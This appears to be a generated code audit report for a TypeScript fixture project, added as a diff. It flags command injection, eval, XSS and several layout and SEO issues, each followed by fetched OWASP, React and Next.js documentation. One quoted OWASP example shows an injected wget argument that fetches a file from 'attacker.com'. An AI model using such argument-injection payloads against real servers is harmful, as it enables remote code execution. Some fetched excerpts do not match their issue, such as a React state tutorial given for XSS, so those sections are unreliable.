@@ -1,0 +1,494 @@
+# Code Audit Report
+> Path: [CWD]/rust/fixtures/projects/ts-app
+> Files scanned: 1 | Issues: 6 | Unique types: 6
+> Categories: all
+
+---
+## [CRITICAL] Command injection — shell exec with dynamic input
+**Category:** security | **Severity:** critical | **Count:** 1
+**Problem:** Passing user-controlled data to shell execution functions enables attackers to run arbitrary OS commands (Remote Code Execution).
+**Fix:** Never pass user input to shell execution. Use child_process.execFile with an argument array. Validate and allowlist all inputs.
+**Files:**
+  - `src/page.tsx:4`
+**Live best practice (official docs):**
+
+_Source: https://cheatsheetseries.owasp.org/cheatsheets/Nodejs_Security_Cheat_Sheet.html (fetched live)_
+
+## Usage¶
+
+```
+node --permission [--allow-<type>=...] app.js
+```
+
+
+---
+## Examples¶
+
+
+Use only `--permission` to restrict all permissions by default:
+
+```
+node --permission index.js
+```
+
+Use `--allow‑fs‑read` to specify which files or directories Node.js is allowed to read. This is especially useful to prevent Local File Inclusion (LFI) vulnerabilities:
+
+```
+node --permission --allow-fs-read=/uploads/ index.js
+```
+
+Use `--allow-fs-write` to specify where Node.js is allowed to write files:
+
+```
+node --permission --allow-fs-write=/uploads/ index.js
+```
+
+Unauthorized access triggers a runtime error:
+
+```
+Error: Access to this API has been restricted
+code: 'ERR_ACCESS_DENIED'
+permission: 'FileSystemRead'
+resource: '/path/to/file'
+```
+
+Other flags:
+
+
+- `--allow-child-process` — allows using `child_process` APIs
+
+- `--allow-worker` — allows usage of `worker_threads` APIs
+
+- `--allow-addons` — enables loading native addons
+
+- `--allow-wasi` — enables usage of WASI modules
+
+
+**Important note:** Symbolic links are followed even if they point outside the allowed paths. This means that relative symlinks can bypass restrictions and grant unintended access. To stay secure make sure no allowed paths include relative symbolic links when using the permission model.
+
+
+For more details refer to the [official documentation](https://nodejs.org/api/permissions.html).
+
+
+
+---
+## Adhere to general application security principles¶
+
+
+This list mainly focuses on issues that are common in Node.js applications, with recommendations and examples. In addition to these, there are general [security by design principles](https://wiki.owasp.org/index.php/Security_by_Design_Principles) that apply to web applications regardless of technologies used in application server. You should also keep those principles in mind while developing your applications. You can always refer to [OWASP Cheat Sheet Series](https://cheatsheetseries.owasp.org/) to learn more about web application vulnerabilities and mitigation techniques used against them.
+
+
+
+---
+## References¶
+
+
+- [Node.js Security Best Practices](https://nodejs.org/learn/getting-started/security-best-practices)
+
+- [Node.js Permissions](https://nodejs.org/api/permissions.html)
+
+- [Express: Production Security Best Practices](https://expressjs.com/en/advanced/best-practice-security/)
+
+---## [CRITICAL] Dynamic code execution — RCE risk
+**Category:** security | **Severity:** critical | **Count:** 1
+**Problem:** The dynamic code execution function runs arbitrary strings as code. User input reaching it is Remote Code Execution.
+**Fix:** Remove all dynamic code execution. Use JSON.parse() for data parsing. Redesign to avoid runtime code evaluation.
+**Files:**
+  - `src/page.tsx:6`
+**Live best practice (official docs):**
+
+_Source: https://cheatsheetseries.owasp.org/cheatsheets/OS_Command_Injection_Defense_Cheat_Sheet.html (fetched live)_
+
+## Layer 1¶
+
+
+**Parameterization:** If available, use structured mechanisms that automatically enforce the separation between data and command. These mechanisms can help provide the relevant quoting and encoding.
+
+
+
+---
+## PHP¶
+
+
+PHP exposes two helper functions when you must pass user input to a shell: `escapeshellarg()` and `escapeshellcmd()`.
+
+
+`escapeshellarg()`: Ensures the user can pass only one parameter to the command, cannot add extra parameters, and cannot execute a different command.
+
+
+`escapeshellcmd()`: Ensures the user can execute only the intended command, can pass unlimited parameters, but cannot execute other commands.
+
+
+It is always preferable to use `escapeshellarg()` rather than `escapeshellcmd()` when dealing with user input.
+
+
+For example, consider this code using `wget` with `escapeshellcmd()`:
+
+```
+$url = $_GET['url'];
+$command = 'wget --directory-prefix=..\temp ' . $url;
+system(escapeshellcmd($command));
+```
+
+If the user provides:
+
+```
+http://victim.com/download.php?url=--directory-prefix=. http://attacker.com/malicious.php
+```
+
+`escapeshellcmd()` will still allow this extra parameter meaning the attacker can override the original `--directory-prefix` option, save the file in the current directory and then achieve remote command execution on the server.
+
+
+The safe approach is to use `escapeshellarg()` so that the URL is treated as a single argument:
+
+```
+$url = $_GET['url'];
+$command = 'wget --directory-prefix=..\temp ' . escapeshellarg($url);
+system($command);
+```
+
+Now the malicious input becomes:
+
+```
+wget --directory-prefix=..\temp '--directory-prefix=. http://attacker.com/malicious.php'
+```
+
+Here, the second `--directory-prefix` is part of the quoted string, not a real option, so the attack fails.
+
+
+In addition, it is good security practice to follow these recommendations:
+
+
+- **Hardcode the command**: never allow the user to choose which executable to run.
+
+- **Hardcode options**: required flags (e.g., `--directory-prefix`) should be in the code, not in user input.
+
+- **Validate and restrict input as much as possible**: apply strict validation rules, whitelists, and format checks to minimize the attack surface.
+
+
+
+---## [CRITICAL] Unsafe HTML injection without sanitization — XSS risk
+**Category:** security | **Severity:** critical | **Count:** 1
+**Problem:** Injecting raw HTML strings enables Cross-Site Scripting (XSS). Any user-controlled value can execute arbitrary scripts.
+**Fix:** Always sanitize with DOMPurify before injecting HTML. Import DOMPurify and call sanitize() on the value.
+**Files:**
+  - `src/page.tsx:10`
+**Live best practice (official docs):**
+
+_Source: https://react.dev/learn.md (fetched live)_
+
+## Updating the screen
+
+Often, you'll want your component to "remember" some information and display it. For example, maybe you want to count the number of times a button is clicked. To do this, add *state* to your component.
+
+First, import [`useState`](/reference/react/useState) from React:
+
+```js
+import { useState } from 'react';
+```
+
+Now you can declare a *state variable* inside your component:
+
+```js
+function MyButton() {
+  const [count, setCount] = useState(0);
+  // ...
+```
+
+You’ll get two things from `useState`: the current state (`count`), and the function that lets you update it (`setCount`). You can give them any names, but the convention is to write `[something, setSomething]`.
+
+The first time the button is displayed, `count` will be `0` because you passed `0` to `useState()`. When you want to change state, call `setCount()` and pass the new value to it. Clicking this button will increment the counter:
+
+```js {5}
+function MyButton() {
+  const [count, setCount] = useState(0);
+
+  function handleClick() {
+    setCount(count + 1);
+  }
+
+  return (
+    <button onClick={handleClick}>
+      Clicked {count} times
+    </button>
+  );
+}
+```
+
+Calling `setCount` tells React to call your component function again. This is called a *re-render*. This time, `count` will be `1`. Then it will be `2`. And so on.
+
+If you render the same component multiple times, each will get its own state. Click each button separately:
+
+<Sandpack>
+
+```js
+import { useState } from 'react';
+
+export default function MyApp() {
+  return (
+    <div>
+      <h1>Counters that update separately</h1>
+      <MyButton />
+      <MyButton />
+    </div>
+  );
+}
+
+function MyButton() {
+  const [count, setCount] = useState(0);
+
+  function handleClick() {
+    setCount(count + 1);
+  }
+
+  return (
+    <button onClick={handleClick}>
+      Clicked {count} times
+    </button>
+  );
+}
+```
+
+```css
+button {
+  display: block;
+  margin-bottom: 5px;
+}
+```
+
+</Sandpack>
+
+Notice how each button "remembers" its own `count` state and doesn't affect other buttons.
+
+
+---
+## Next Steps
+
+By now, you know the basics of how to write React code!
+
+Check out the [Tutorial](/learn/tutorial-tic-tac-toe) to put them into practice and build your first mini-app with React.
+
+---
+
+
+---## [HIGH] Image missing width/height — causes CLS
+**Category:** layout | **Severity:** high | **Count:** 1
+**Problem:** Images without explicit width and height cause Cumulative Layout Shift (CLS) — a Core Web Vital that affects search ranking.
+**Fix:** Add explicit width and height props, or use fill with a sized wrapper. In Next.js always use next/image.
+**Files:**
+  - `src/page.tsx:9`
+**Live best practice (official docs):**
+
+_Source: https://web.dev/articles/optimize-cls (fetched live)_
+
+## Images without dimensions
+
+Always include `width` and `height` size attributes on your images and video elements. Alternatively, reserve the required space with [CSS `aspect-ratio`](https://web.dev/articles/aspect-ratio.md.txt) or similar. This approach ensures that the browser can allocate the correct amount of space in the document while the image is loading.
+Images without width and height specified. Images with width and height specified.  Lighthouse 6.0 impact of setting image dimensions on CLS.
+
+
+---
+## History of `width` and `height` attributes on images
+
+In the early days of the web, developers would add `width` and `height` attributes to their `<img>` tags to ensure sufficient space was allocated on the page before the browser started fetching images. This would minimize reflow and re-layout.
+
+```html
+<img src="puppy.jpg" width="640" height="360" alt="Puppy with balloons">
+```
+
+`width` and `height` in this example don't include units. These "pixel" dimensions would ensure that the browser reserved a 640x360 area in the page's layout. The image would stretch to fit this space, regardless of whether the true dimensions matched it.
+
+When [Responsive Web Design](https://www.smashingmagazine.com/2011/01/guidelines-for-responsive-web-design/) was introduced, developers began to omit `width` and `height` and started using CSS to resize images instead:
+
+```css
+img {
+  width: 100%; /* or max-width: 100%; */
+  height: auto;
+}
+```
+
+However, because the image size isn't specified, space can't be allocated for it until the browser starts to download it and can determine its dimensions. As images load, text shifts down the page to make room for them, creating a confusing and frustrating user experience.
+
+This is where aspect ratio comes in. The aspect ratio of an image is the ratio of its width to its height. It's common to see this expressed as two numbers separated by a colon (for example, 16:9 or 4:3). For an x:y aspect ratio, the image is x units wide and y units high.
+
+This means if we know one of the dimensions, the other can be determined. For a 16:9 aspect ratio:
+
+- If puppy.jpg has a 360px height, width is 360 x (16 / 9) = 640px
+- If puppy.jpg has a 640px width, height is 640 x (9 / 16) = 360px
+
+Knowing the aspect ratio for an image allows the browser to calculate and reserve sufficient space for the height and associated area.
+
+
+---## [MEDIUM] Page without metadata export — missing SEO
+**Category:** nextjs | **Severity:** medium | **Count:** 1
+**Problem:** Pages without an exported metadata object or generateMetadata function have no title or description, harming SEO and social sharing.
+**Fix:** Add `export const metadata: Metadata = { title: '...', description: '...' }` to every page.tsx.
+**Files:**
+  - `src/page.tsx:3`
+**Live best practice (official docs):**
+
+_Source: https://nextjs.org/docs/app/api-reference/functions/generate-metadata (fetched live)_
+
+## The `metadata` object
+
+To define static metadata, export a `Metadata` object from a `layout.js` or `page.js` file.
+
+**TypeScript**
+
+```tsx title="layout.tsx | page.tsx" 
+import type { Metadata } from 'next'
+
+export const metadata: Metadata = {
+  title: '...',
+  description: '...',
+}
+
+export default function Page() {}
+```
+
+**JavaScript**
+
+```jsx title="layout.js | page.js" 
+export const metadata = {
+  title: '...',
+  description: '...',
+}
+
+export default function Page() {}
+```
+
+> See the Metadata Fields for a complete list of supported options.
+
+
+---
+## Why `generateMetadata` is Server Component only
+
+`generateMetadata` and the `metadata` export are only supported in Server Components because metadata must be resolved on the server before the page component is rendered. This allows Next.js to include the metadata in the initial HTML response.
+
+If you need to use Client Component features, keep your `page.tsx` as a Server Component and move the Client Component logic to a separate file:
+
+**TypeScript**
+
+```tsx title="app/page.tsx" 
+import type { Metadata } from 'next'
+import { InteractiveComponent } from './interactive-component'
+
+export const metadata: Metadata = {
+  title: 'My Page',
+}
+
+export default function Page() {
+  return <InteractiveComponent />
+}
+```
+
+```tsx title="app/interactive-component.tsx" 
+'use client'
+
+export function InteractiveComponent() {
+  // Client-side interactivity (hooks, event handlers, etc.)
+}
+```
+
+**JavaScript**
+
+```jsx title="app/page.js" 
+import { InteractiveComponent } from './interactive-component'
+
+export const metadata = {
+  title: 'My Page',
+}
+
+export default function Page() {
+  return <InteractiveComponent />
+}
+```
+
+```jsx title="app/interactive-component.js" 
+'use client'
+
+export function InteractiveComponent() {
+  // Client-side interactivity (hooks, event handlers, etc.)
+}
+```
+
+
+---
+## `description`
+
+```jsx title="layout.js | page.js"
+export const metadata = {
+  description: 'The React Framework for the Web',
+}
+```
+
+```html title="<head> output"
+
+```
+
+
+---
+## With parent metadata
+
+```tsx title="layout.tsx | page.tsx"
+import type { Metadata, ResolvingMetadata } from 'next'
+
+export async function generateMetadata(
+  { params, searchParams }: Props,
+  parent: ResolvingMetadata
+): Promise<Metadata> {
+  return {
+    title: 'Next.js',
+  }
+}
+```
+
+
+---## [MEDIUM] console.log in production code
+**Category:** node | **Severity:** medium | **Count:** 1
+**Problem:** console.log statements leak internal data structures, variable values, and potential secrets to server logs and browser consoles.
+**Fix:** Remove console.log before deploying. Use a structured logger (pino, winston) with log levels for intentional server-side logging.
+**Files:**
+  - `src/page.tsx:5`
+**Live best practice (official docs):**
+
+_Source: https://cheatsheetseries.owasp.org/cheatsheets/Nodejs_Security_Cheat_Sheet.html (fetched live)_
+
+## Perform application activity logging¶
+
+
+Ensure Node.js applications log security-relevant events—such as authentication failures, authorization decisions, input validation failures, administrative actions, and unhandled errors—to support incident detection and response.
+
+
+Use an actively maintained logging framework, such as [Pino](https://github.com/pinojs/pino) or [Winston](https://github.com/winstonjs/winston), to generate structured logs (such as JSON). Structured logging separates event metadata from log message text, simplifying automated ingestion, correlation, and querying in centralized log management systems. When logging untrusted input, sanitize or encode newline characters and control sequences to mitigate log injection attacks, as structured serializers do not automatically neutralize all injection risks in downstream log viewers or SIEM pipelines.
+
+
+Never write sensitive data to application logs, including passwords, API keys, session tokens, authorization headers, or sensitive personal data. When logging HTTP requests or error contexts, explicitly filter, redact, or mask sensitive fields and headers before outputting log records.
+
+
+For comprehensive guidance on security event taxonomies, data sanitization, log protection, and tamper resistance, see the [Logging Cheat Sheet](Logging_Cheat_Sheet.html).
+
+
+
+---
+## Monitor the event loop¶
+
+
+When your application server is under heavy network traffic, it may not be able to serve its users. This is essentially a type of [Denial of Service (DoS)](https://cheatsheetseries.owasp.org/cheatsheets/Denial_of_Service_Cheat_Sheet.html) attack. The [toobusy-js](https://www.npmjs.com/package/toobusy-js) module allows you to monitor the event loop. It keeps track of the response time, and when it goes beyond a certain threshold, this module can indicate your server is too busy. In that case, you can stop processing incoming requests and send them `503 Server Too Busy` message so that your application stay responsive. Example use of the [toobusy-js](https://www.npmjs.com/package/toobusy-js) module is shown here:
+
+```
+const toobusy = require('toobusy-js');
+const express = require('express');
+const app = express();
+app.use(function(req, res, next) {
+    if (toobusy()) {
+        // log if you see necessary
+        res.status(503).send("Server Too Busy");
+    } else {
+    next();
+    }
+});
+```
+
+
+---
